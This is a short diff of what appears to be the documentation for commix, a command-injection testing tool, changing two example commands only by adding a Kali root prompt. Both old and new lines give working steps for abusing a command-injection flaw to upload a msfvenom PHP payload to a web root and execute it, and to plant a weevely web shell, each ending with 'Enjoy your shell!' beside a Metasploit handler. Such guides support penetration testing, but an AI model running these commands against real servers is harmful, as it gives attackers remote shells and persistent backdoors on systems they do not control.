@@ -22,7 +22,7 @@ msf exploit(handler) > exploit
 ```
 **Step 3: Use commix to create "msfvenom.php" file on target's "/var/www/" directory and execute it.**
 
-`python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/msfvenom.php" --file-dest="/var/www/msfvenom.php" --os-cmd="php -f /var/www/msfvenom.php"`
+`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/msfvenom.php" --file-dest="/var/www/msfvenom.php" --os-cmd="php -f /var/www/msfvenom.php"`
 
 **Step 4: Enjoy your shell!**
 
@@ -50,7 +50,7 @@ weevely generate commix
 
 **Step 2 : Use commix to create "weevely.php" file on target's "var/www/html/cmd/" directory.**
 
-`python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/weevely.php" --file-dest="/var/www/html/cmd/"`
+`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/weevely.php" --file-dest="/var/www/html/cmd/"`
 
 **Step 3 : Enjoy your shell!**
 
